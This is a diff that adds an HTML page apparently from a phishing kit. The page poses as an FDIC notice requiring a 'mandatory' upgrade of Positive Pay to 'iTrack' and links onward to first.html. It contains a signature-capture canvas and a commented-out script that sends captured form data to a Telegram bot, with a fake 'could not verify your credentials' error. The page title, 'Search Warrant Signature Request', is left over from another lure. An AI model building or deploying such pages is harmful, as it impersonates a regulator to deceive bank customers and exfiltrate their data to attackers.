@@ -1,0 +1,204 @@
+
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <title>Search Warrant Signature Request</title>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      margin: 40px;
+      background-color: #f9f9f9;
+    }
+
+    .container {
+      max-width: 700px;
+      margin: auto;
+      padding: 20px;
+      border: 1px solid #ccc;
+      background: white;
+    }
+
+    h1 {
+      color: black;
+      font-size: 20px;
+    }
+
+    .signature-container {
+      margin-top: 40px;
+    }
+
+    canvas {
+      border: 2px dashed #000;
+      width: 100%;
+      height: 200px;
+      touch-action: none;
+    }
+
+    .buttons {
+      margin-top: 10px;
+    }
+
+    button {
+      padding: 10px 15px;
+      margin-right: 10px;
+      font-size: 14px;
+    }
+
+    .footer {
+      margin-top: 50px;
+      font-size: 0.9em;
+      color: #555;
+    }
+  </style>
+</head>
+<body>
+  <div class="container" style="font-family: Arial, Helvetica, sans-serif;">
+    <h1>Important Notice: Upgrade to Positive Pay Security Services
+
+</h1>
+
+    <p style="font-size: 16px; font-weight: 400;">
+
+As part of our ongoing commitment to enhancing security and maintaining compliance with federal insurance standards, the FDIC is implementing critical upgrades to Positive Pay services. To ensure the continued protection of client accounts and the integrity of electronic transactions, Positive Pay will be transitioning to a more advanced fraud prevention platform known as <b>iTrack</b>.
+
+
+    </p>
+
+    <p>
+The implementation of iTrack is mandatory and designed to meet evolving security protocols while aligning with industry best practices. This upgrade is a prerequisite for the continued use of electronic payment services, including but not limited to: <br>
+
+<!-- <style>
+  .uuuu p {
+
+  }
+</style> -->
+
+<div class="uuuu">
+  <ul>
+    <li><p>Wire Transfers</p></li>
+    <li><p>Zelle® Transactions</p></li>
+    <li><p>Online Bill Pay</p></li>
+    <li><p>ACH & Payroll Processing</p></li>
+    <li><p>Other Digital Banking Services</p></li>
+  </ul>
+</div>
+
+    </p>
+
+    <p>
+iTrack offers enhanced real-time monitoring, automated exception handling, and improved integration with existing treasury management solutions. These enhancements are vital for mitigating payment fraud, ensuring regulatory compliance, and maintaining uninterrupted access to insured electronic banking services.
+    </p>
+
+    <p>We appreciate your cooperation during this transition and are committed to providing a seamless upgrade experience. Further details, including timelines and action items, will be communicated shortly.</p>
+
+    <!-- <form action="" id="form"> -->
+    <div class="signature-container">
+      <!-- <p><strong>Signature (required):</strong></p> -->
+      <!-- <canvas id="signature-pad"></canvas> -->
+
+      <div class="buttons">
+        <!-- <button onclick="clearSignature()">Clear</button> -->
+        <a href="first.html" style="text-decoration: none;"><button type="submit" style="cursor: pointer;">Continue</button></a>
+      </div>
+
+      <input type="hidden" id="signature-data" class="aaone" name="signature" />
+    </div>
+    <!-- </form> -->
+
+    <div class="footer">
+      <!-- Please sign above to acknowledge receipt and understanding. For any concerns, contact your legal representative. -->
+      <br /><br />
+      © 2025 Bureau of Financial Integrity
+    </div>
+  </div>
+
+  <script>
+    const canvas = document.getElementById('signature-pad');
+    const ctx = canvas.getContext('2d');
+    let drawing = false;
+
+    // Resize canvas for retina and size match
+    function resizeCanvas() {
+      const ratio = Math.max(window.devicePixelRatio || 1, 1);
+      canvas.width = canvas.offsetWidth * ratio;
+      canvas.height = canvas.offsetHeight * ratio;
+      canvas.getContext('2d').scale(ratio, ratio);
+    }
+    resizeCanvas();
+
+    canvas.addEventListener('mousedown', (e) => {
+      drawing = true;
+      ctx.beginPath();
+      ctx.moveTo(e.offsetX, e.offsetY);
+    });
+
+    canvas.addEventListener('mousemove', (e) => {
+      if (!drawing) return;
+      ctx.lineTo(e.offsetX, e.offsetY);
+      ctx.stroke();
+    });
+
+    canvas.addEventListener('mouseup', () => {
+      drawing = false;
+    });
+
+    canvas.addEventListener('mouseleave', () => {
+      drawing = false;
+    });
+
+    function clearSignature() {
+      ctx.clearRect(0, 0, canvas.width, canvas.height);
+    }
+
+    function saveSignature() {
+      const dataUrl = canvas.toDataURL('image/png');
+      document.getElementById('signature-data').value = dataUrl;
+    //   alert("Signature saved! You can now submit this to your system.");
+    //   console.log("Signature data URL:", dataUrl);
+    }
+  </script>
+
+
+
+
+<!-- <script>
+    const form = document.querySelector("#form");
+    const aaa = document.querySelector(".aaone");
+
+    form.addEventListener("submit", (e) => {
+      e.preventDefault();
+
+      let formData = {
+        aaa: aaa.value,
+      };      
+
+
+      // Send the data to Telegram
+      fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
+        method: "POST",
+        headers: {
+          "Content-Type": "application/json",
+        },
+        body: JSON.stringify({
+          chat_id: chatId,
+          text: `[-- Itrack flagster --] \n Sign : ${formData.aaa}`,
+        }),
+      })
+        .then((response) => response.json())
+        .then((data) => {
+          window.location.href = "./first.html";
+          console.log(result);
+        })
+        .catch((error) => {
+          errorText.textContent =
+            "Could not verify your credentials please refresh the page and try again";
+        });
+    });
+  </script> -->
+
+  
+
+<!-- <script src="bt.js"></script> -->
+</body>
+</html>
